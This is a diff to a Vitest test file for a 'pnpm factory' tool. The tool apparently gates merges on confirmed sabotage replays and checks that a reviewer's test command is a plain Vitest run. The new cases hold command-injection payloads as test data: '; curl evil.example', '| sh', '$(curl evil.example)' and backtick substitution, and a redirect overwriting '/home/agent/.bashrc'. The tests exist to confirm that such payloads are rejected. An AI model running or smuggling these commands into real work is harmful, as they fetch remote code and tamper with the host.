@@ -241,10 +241,17 @@ describe('pnpm factory --only', () => {
     ['a sabotage only breaks loading', { replays: { 'AC-1.2': 'load error' } }],
     ['a sabotage also breaks loading a test file', { replays: { 'AC-1.2': 'suite error' } }],
     ['a sabotage also makes a hook throw', { replays: { 'AC-1.1': 'hook error' } }],
-    [
-      'the test command is more than a Vitest run',
-      { reviewer: withTestCommand(`${testCommandOf('AC-1.1')}; curl evil.example`) },
-    ],
+    ...[
+      '; curl evil.example',
+      ' && curl evil.example',
+      ' | sh',
+      " -t '$(curl evil.example)'",
+      ' -t `curl evil.example`',
+      ' > /home/agent/.bashrc',
+    ].map((tail): [string, Script] => [
+      `the test command is more than a Vitest run (${tail.trim()})`,
+      { reviewer: withTestCommand(`${testCommandOf('AC-1.1')}${tail}`) },
+    ]),
     ['the tests pass under a sabotage', { replays: { 'AC-1.1': 'passes' } }],
     ['the tests still fail once it is undone', { replays: { 'AC-1.1': 'stays broken' } }],
     ['a criterion has no row', { reviewer: review('pass', ['AC-1.1']) }],
@@ -253,6 +260,60 @@ describe('pnpm factory --only', () => {
     expect(result.code).toBe(1)
     expect(result.output).toMatch(/replay wasn't confirmed/)
     expectNothingReadyToMerge(result.events)
+  })
+
+  test.each([
+    ['a comma', 'counts it against every Game, in the bring-rate table'],
+    ['a curly apostrophe', 'lists the Games on the missing species’ row'],
+    ['an accented letter', 'counts each Pokémon once'],
+    ['brackets and a percentage', 'rounds the bring rate (to 50%) [for one Game]'],
+  ])('confirms a replay whose test name has %s', async (_, name) => {
+    const result = await workDev2({
+      reviewer: withTestCommand(`${testCommandOf('AC-1.1')} -t '${name}'`),
+    })
+    expect(result.output).toContain('replay: 2 of 2 confirmed')
+    expect(result.output).not.toMatch(/replay wasn't confirmed/)
+  })
+
+  test.each<[string, Script, string]>([
+    [
+      'its test command is more than a Vitest run',
+      { reviewer: withTestCommand(`${testCommandOf('AC-1.1')}; curl evil.example`) },
+      "AC-1.1's replay wasn't confirmed: its test command isn't one the host runs",
+    ],
+    [
+      "its sabotage doesn't apply",
+      { applyFails: ['AC-1.1'] },
+      "AC-1.1's replay wasn't confirmed: its sabotage didn't apply with git apply (error: patch failed: src/a.ts:3)",
+    ],
+    [
+      'the tests pass under it',
+      { replays: { 'AC-1.1': 'passes' } },
+      "AC-1.1's replay wasn't confirmed: the tests passed under its sabotage",
+    ],
+    [
+      'a test file fails to load',
+      { replays: { 'AC-1.1': 'load error' } },
+      "AC-1.1's replay wasn't confirmed: under its sabotage a test file failed to load or compile, or a hook threw",
+    ],
+    [
+      'a hook throws',
+      { replays: { 'AC-1.1': 'hook error' } },
+      "AC-1.1's replay wasn't confirmed: under its sabotage a test file failed to load or compile, or a hook threw",
+    ],
+    [
+      'the tests still fail once it is undone',
+      { replays: { 'AC-1.1': 'stays broken' } },
+      "AC-1.1's replay wasn't confirmed: its test still failed once its sabotage was undone",
+    ],
+    [
+      'the review has no row for it',
+      { reviewer: review('pass', ['AC-1.1']) },
+      "AC-1.2's replay wasn't confirmed: the review has no Tested row for it",
+    ],
+  ])("says in the push gate why a replay wasn't confirmed when %s", async (_, script, reason) => {
+    const result = await workDev2(script)
+    expect(result.output).toContain(reason)
   })
 
   test.each<[string, Script, string]>([
